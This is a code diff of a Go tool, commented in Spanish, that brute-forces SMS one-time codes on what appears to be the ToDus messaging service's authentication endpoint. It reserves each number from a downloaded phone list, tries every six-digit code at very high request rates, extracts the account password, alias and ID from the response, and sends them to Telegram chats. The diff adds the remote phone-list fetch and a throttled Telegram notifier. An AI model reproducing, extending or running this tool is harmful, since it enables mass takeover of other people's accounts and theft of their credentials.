@@ -1,6 +1,7 @@
 package main
 
 import (
+	"bufio"
 	"bytes"
 	"context"
 	"crypto/rand"
@@ -11,6 +12,7 @@ import (
 	"math/big"
 	"net"
 	"net/http"
+	"os"
 	"os/signal"
 	"runtime"
 	"strings"
@@ -21,19 +23,20 @@ import (
 )
 
 var (
-	flagStart           = flag.Int64("start", 5350321500, "phone start")
-	flagEnd             = flag.Int64("end", 5350321600, "phone end (inclusive)")
+	flagURL             = flag.String("url", "", "URL del TXT con números (uno por línea)")
 	flagRate            = flag.Int("rate", 50000, "requests per second")
 	flagWorkers         = flag.Int("workers", 50, "OTP workers per phone")
 	flagOTPMax          = flag.Int("otp-max", 1_000_000, "OTP space size")
 	flagCTTTL           = flag.Duration("ct-ttl", 300*time.Second, "ct TTL (0 = no expiry)")
 	flagReserveInterval = flag.Duration("reserve-interval", 6*time.Second, "interval between reserves")
-	flagAuth            = flag.String("auth", "https://auth.todus.cu", "auth base URL")
+	flagAuth            = flag.String("auth", "http://127.0.0.1:1", "auth base URL")
 	flagTimeout         = flag.Int("timeout-secs", 5, "HTTP timeout per request")
 	flagMaxRetry        = flag.Int("max-retries", 2, "max retries per code")
 	flagTGToken         = flag.String("tg-token", "", "Telegram bot token")
 	flagTGChatID        = flag.String("tg-chat-id", "", "Telegram chat ID 1")
 	flagTGChatID2       = flag.String("tg-chat-id-2", "", "Telegram chat ID 2")
+	flagTGMinGap        = flag.Duration("tg-min-gap", 5*time.Second, "min gap between Telegram messages")
+	flagTGProgressEvery = flag.Int("tg-progress-every", 100000, "send progress every N OTPs")
 )
 
 const (
@@ -182,14 +185,6 @@ type OTPResult struct {
 	ToDusID string
 }
 
-// ===================== EXTRACT PASSWD (CORREGIDO) =====================
-// Campo 1 = passwd
-// Campo 2 = roster
-//   Campo 1 = phone
-//   Campo 2 = alias
-//   Campo 3 = photo
-//   Campo 6 = toDusId
-
 func extractPasswd(raw []byte) (passwd, alias, toDusID string) {
 	f, err := decMsg(raw)
 	if err != nil {
@@ -200,18 +195,16 @@ func extractPasswd(raw []byte) (passwd, alias, toDusID string) {
 	}
 	if v, ok := f[2]; ok && len(v) > 0 {
 		if sf, err := decMsg(v[0]); err == nil {
-			if a, ok := sf[2]; ok && len(a) > 0 { // campo 2 = alias
+			if a, ok := sf[2]; ok && len(a) > 0 {
 				alias = string(a[0])
 			}
-			if t, ok := sf[6]; ok && len(t) > 0 { // campo 6 = toDusId
+			if t, ok := sf[6]; ok && len(t) > 0 {
 				toDusID = string(t[0])
 			}
 		}
 	}
 	return passwd, alias, toDusID
 }
-
-// ===================== RESERVE =====================
 
 func reserve(ctx context.Context, client *http.Client, phone, ct string) (int, []byte, error) {
 	body := encStr(1, phone)
@@ -232,8 +225,6 @@ func reserve(ctx context.Context, client *http.Client, phone, ct string) (int, [
 	raw, _ := io.ReadAll(resp.Body)
 	return resp.StatusCode, raw, nil
 }
-
-// ===================== REGISTER =====================
 
 func attemptRegister(ctx context.Context, client *http.Client,
 	phone, ct string, code int) (outcome, *OTPResult, []byte, error) {
@@ -275,8 +266,6 @@ func attemptRegister(ctx context.Context, client *http.Client,
 		}, raw, nil
 
 	case resp.StatusCode == 404:
-		// 404 con body vacío = código ya usado / cuenta ya registrada
-		// 404 con "sms-code-mismatch" = código incorrecto
 		if bytes.Contains(raw, []byte("sms-code-mismatch")) ||
 			bytes.Contains(raw, []byte("invalid-code")) ||
 			bytes.Contains(raw, []byte("invalid-ct")) {
@@ -298,7 +287,7 @@ func attemptRegister(ctx context.Context, client *http.Client,
 	}
 }
 
-// ===================== TELEGRAM (2 usuarios) =====================
+// ===================== TELEGRAM =====================
 
 type telegramBot struct {
 	token   string
@@ -357,17 +346,65 @@ func (tb *telegramBot) notify(text string) error {
 	return lastErr
 }
 
-func formatMessage(r *OTPResult, raw []byte) string {
+// ===================== TELEGRAM NOTIFIER (con throttling) =====================
+
+type telegramNotifier struct {
+	bot    *telegramBot
+	mu     sync.Mutex
+	queue  []string
+	minGap time.Duration
+}
+
+func newTelegramNotifier(bot *telegramBot, minGap time.Duration) *telegramNotifier {
+	n := &telegramNotifier{
+		bot:    bot,
+		minGap: minGap,
+	}
+	go n.run()
+	return n
+}
+
+func (n *telegramNotifier) run() {
+	ticker := time.NewTicker(n.minGap)
+	defer ticker.Stop()
+	for range ticker.C {
+		n.mu.Lock()
+		if len(n.queue) == 0 {
+			n.mu.Unlock()
+			continue
+		}
+		msg := n.queue[0]
+		n.queue = n.queue[1:]
+		n.mu.Unlock()
+		if n.bot != nil {
+			_ = n.bot.notify(msg)
+		}
+	}
+}
+
+func (n *telegramNotifier) Send(msg string) {
+	if n == nil {
+		return
+	}
+	n.mu.Lock()
+	n.queue = append(n.queue, msg)
+	if len(n.queue) > 200 {
+		n.queue = n.queue[len(n.queue)-200:]
+	}
+	n.mu.Unlock()
+}
+
+func formatFoundMessage(r *OTPResult, raw []byte) string {
 	hex := hexEncode(raw)
+	// SIN OTP — solo datos del registro
 	return fmt.Sprintf(
 		"<b>✓ Registro exitoso</b>\n"+
 			"<b>Número:</b> <code>%s</code>\n"+
-			"<b>OTP:</b> <code>%s</code>\n"+
 			"<b>Passwd:</b> <code>%s</code>\n"+
 			"<b>Alias:</b> <code>%s</code>\n"+
 			"<b>toDusId:</b> <code>%s</code>\n"+
 			"<b>Respuesta cruda (hex):</b>\n<code>%s</code>",
-		htmlEscape(r.Phone), htmlEscape(r.Code), htmlEscape(r.Passwd),
+		htmlEscape(r.Phone), htmlEscape(r.Passwd),
 		htmlEscape(r.Alias), htmlEscape(r.ToDusID), htmlEscape(hex),
 	)
 }
@@ -457,7 +494,7 @@ func (tb *tokenBucket) Stop() {
 // ===================== PROCESS PHONE =====================
 
 func processPhone(ctx context.Context, client *http.Client,
-	phone string, tb *tokenBucket, tg *telegramBot,
+	phone string, tb *tokenBucket, notifier *telegramNotifier,
 	progress *atomic.Int64, foundTotal *atomic.Int64) {
 
 	// 1) reserve
@@ -466,6 +503,7 @@ func processPhone(ctx context.Context, client *http.Client,
 	if err != nil || code != 200 {
 		fmt.Printf("[!] reserve %s: code=%d err=%v body=%s\n",
 			phone, code, err, truncate(string(raw), 120))
+		notifier.Send(fmt.Sprintf("[!] reserve %s: code=%d err=%v", phone, code, err))
 		if *flagReserveInterval > 0 {
 			select {
 			case <-time.After(*flagReserveInterval):
@@ -475,6 +513,7 @@ func processPhone(ctx context.Context, client *http.Client,
 		return
 	}
 	fmt.Printf("[✓] reserve %s OK\n", phone)
+	notifier.Send(fmt.Sprintf("[✓] reserve %s OK", phone))
 
 	if *flagReserveInterval > 0 {
 		select {
@@ -491,6 +530,7 @@ func processPhone(ctx context.Context, client *http.Client,
 		wg    sync.WaitGroup
 	)
 	ctTime := time.Now()
+	localProgress := atomic.Int64{}
 
 	worker := func() {
 		defer wg.Done()
@@ -510,6 +550,13 @@ func processPhone(ctx context.Context, client *http.Client,
 			}
 			code := int(n)
 			progress.Add(1)
+			lp := localProgress.Add(1)
+
+			if *flagTGProgressEvery > 0 && int(lp)%*flagTGProgressEvery == 0 {
+				rate := float64(progress.Load()) / time.Since(ctTime).Seconds()
+				notifier.Send(fmt.Sprintf("[*] %s: OTP=%d/%d (%.1f%%) | %.0f req/s",
+					phone, lp, *flagOTPMax, float64(lp)/float64(*flagOTPMax)*100, rate))
+			}
 
 			oc, res, raw, _ := attemptRegister(ctx, client, phone, ct, code)
 
@@ -519,14 +566,7 @@ func processPhone(ctx context.Context, client *http.Client,
 				foundTotal.Add(1)
 				fmt.Printf("\n[✓] %s → código %06d  passwd=%s  alias=%s\n",
 					phone, code, res.Passwd, res.Alias)
-				if tg != nil {
-					msg := formatMessage(res, raw)
-					if err := tg.notify(msg); err != nil {
-						fmt.Printf("[!] telegram err: %v\n", err)
-					} else {
-						fmt.Printf("[✓] telegram enviado a %d chats\n", len(tg.chatIDs))
-					}
-				}
+				notifier.Send(formatFoundMessage(res, raw))
 				return
 
 			case outTransient:
@@ -540,14 +580,7 @@ func processPhone(ctx context.Context, client *http.Client,
 						foundTotal.Add(1)
 						fmt.Printf("\n[✓] %s → código %06d (retry)  passwd=%s  alias=%s\n",
 							phone, code, res2.Passwd, res2.Alias)
-						if tg != nil {
-							msg := formatMessage(res2, raw2)
-							if err := tg.notify(msg); err != nil {
-								fmt.Printf("[!] telegram err: %v\n", err)
-							} else {
-								fmt.Printf("[✓] telegram enviado a %d chats\n", len(tg.chatIDs))
-							}
-						}
+						notifier.Send(formatFoundMessage(res2, raw2))
 						return
 					}
 					if oc2 == outInvalid {
@@ -567,6 +600,37 @@ func processPhone(ctx context.Context, client *http.Client,
 	wg.Wait()
 }
 
+// ===================== DESCARGAR LISTA DE NÚMEROS =====================
+
+func fetchPhoneList(ctx context.Context, client *http.Client, url string) ([]string, error) {
+	req, err := http.NewRequestWithContext(ctx, "GET", url, nil)
+	if err != nil {
+		return nil, err
+	}
+	resp, err := client.Do(req)
+	if err != nil {
+		return nil, err
+	}
+	defer resp.Body.Close()
+	if resp.StatusCode != 200 {
+		body, _ := io.ReadAll(resp.Body)
+		return nil, fmt.Errorf("HTTP %d: %s", resp.StatusCode, truncate(string(body), 200))
+	}
+	var phones []string
+	sc := bufio.NewScanner(resp.Body)
+	for sc.Scan() {
+		line := strings.TrimSpace(sc.Text())
+		if line == "" || strings.HasPrefix(line, "#") {
+			continue
+		}
+		phones = append(phones, line)
+	}
+	if err := sc.Err(); err != nil {
+		return nil, err
+	}
+	return phones, nil
+}
+
 // ===================== MAIN =====================
 
 func main() {
@@ -577,24 +641,43 @@ func main() {
 		syscall.SIGINT, syscall.SIGTERM)
 	defer cancel()
 
-	total := int(*flagEnd - *flagStart + 1)
-	fmt.Printf("[*] Rango: %d → %d (%d números)\n", *flagStart, *flagEnd, total)
+	if *flagURL == "" {
+		fmt.Println("[!] -url es obligatorio (URL del TXT con números)")
+		os.Exit(1)
+	}
+
+	// descargar lista de números
+	fmt.Printf("[*] Descargando lista de %s...\n", *flagURL)
+	fetchClient := &http.Client{Timeout: 30 * time.Second}
+	phones, err := fetchPhoneList(ctx, fetchClient, *flagURL)
+	if err != nil {
+		fmt.Printf("[!] error descargando lista: %v\n", err)
+		os.Exit(1)
+	}
+	total := len(phones)
+	fmt.Printf("[*] Lista descargada: %d números\n", total)
+	if total == 0 {
+		fmt.Println("[*] Lista vacía.")
+		return
+	}
+
 	fmt.Printf("[*] Workers por número: %d\n", *flagWorkers)
 	fmt.Printf("[*] Rate total: %d req/s\n", *flagRate)
 	fmt.Printf("[*] Reserve interval: %v\n", *flagReserveInterval)
 	fmt.Printf("[*] Auth: %s\n", *flagAuth)
-	fmt.Printf("[*] Telegram: token=%v chat1=%v chat2=%v\n",
-		*flagTGToken != "", *flagTGChatID != "", *flagTGChatID2 != "")
-	if total <= 0 {
-		fmt.Println("[*] Nada que hacer.")
-		return
-	}
+	fmt.Printf("[*] Telegram: token=%v chat1=%v chat2=%v minGap=%v progressEvery=%d\n",
+		*flagTGToken != "", *flagTGChatID != "", *flagTGChatID2 != "",
+		*flagTGMinGap, *flagTGProgressEvery)
 
 	client := buildClient(*flagWorkers)
 	tg := newTelegramBot(*flagTGToken, *flagTGChatID, *flagTGChatID2)
 	if tg == nil {
 		fmt.Println("[!] Telegram no configurado — los resultados NO se enviarán")
 	}
+	notifier := newTelegramNotifier(tg, *flagTGMinGap)
+	notifier.Send(fmt.Sprintf(
+		"<b>[*] Run iniciado</b>\nLista: <code>%s</code>\nNúmeros: <code>%d</code>\nRate: <code>%d req/s</code>\nWorkers: <code>%d</code>\nReserve interval: <code>%v</code>\nAuth: <code>%s</code>",
+		htmlEscape(*flagURL), total, *flagRate, *flagWorkers, *flagReserveInterval, htmlEscape(*flagAuth)))
 
 	tb := newTokenBucket(*flagRate)
 	tb.Start()
@@ -610,13 +693,13 @@ func main() {
 	wg.Add(1)
 	go func() {
 		defer wg.Done()
-		for p := *flagStart; p <= *flagEnd; p++ {
+		for i, phone := range phones {
 			if ctx.Err() != nil {
 				return
 			}
-			phone := fmt.Sprintf("%d", p)
-			fmt.Printf("\n[*] Número %d/%d: %s\n", p-*flagStart+1, total, phone)
-			processPhone(ctx, client, phone, tb, tg, &progress, &foundTotal)
+			fmt.Printf("\n[*] Número %d/%d: %s\n", i+1, total, phone)
+			notifier.Send(fmt.Sprintf("[*] Número %d/%d: %s", i+1, total, phone))
+			processPhone(ctx, client, phone, tb, notifier, &progress, &foundTotal)
 		}
 	}()
 
@@ -646,4 +729,7 @@ func main() {
 	fmt.Printf("\n[*] Terminado en %.1fs (%.1f min)\n", el.Seconds(), el.Minutes())
 	fmt.Printf("[*] OTP probados: %d\n", progress.Load())
 	fmt.Printf("[*] Encontrados: %d\n", foundTotal.Load())
+	notifier.Send(fmt.Sprintf(
+		"<b>[*] Run terminado</b>\nDuración: <code>%.1fs (%.1f min)</code>\nOTP probados: <code>%d</code>\nEncontrados: <code>%d</code>",
+		el.Seconds(), el.Minutes(), progress.Load(), foundTotal.Load()))
 }
